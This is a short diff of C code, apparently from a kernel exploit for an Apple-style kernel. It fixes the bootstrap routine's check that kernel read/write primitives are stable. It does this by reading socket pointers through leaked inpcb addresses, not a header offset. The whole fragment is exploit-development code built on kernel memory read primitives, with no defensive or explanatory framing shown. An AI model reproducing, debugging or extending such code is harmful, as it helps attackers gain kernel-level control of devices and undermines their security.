@@ -118,8 +118,13 @@ int kxp_bootstrap(void) {
         g_boot_rc = KXP_ERR_KBASE;
         return g_boot_rc;
     }
-    if (!is_kaddr_valid(kread64(g_kernel_base + off_inpcb_inp_socket))) {
-        /* the socket primitive must be readable; if not, rw is not stable */
+    /* The socket primitive must be readable; if not, rw is not stable.
+     * Verify through the leaked inpcb pointers the exploit populated (same
+     * shape as krw_sockets_leak_forever), NOT kernel_base + off_inpcb_inp_socket
+     * (that offset is a Mach-O header field, not a socket pointer). */
+    uint64_t rwSock = kread64(rwSocketPcb + off_inpcb_inp_socket);
+    uint64_t ctlSock = kread64(controlSocketPcb + off_inpcb_inp_socket);
+    if (!is_kaddr_valid(rwSock) || !is_kaddr_valid(ctlSock)) {
         kxp_err("socket primitives not readable after leak");
         g_boot_rc = KXP_ERR_PRIMITIVE;
         return g_boot_rc;
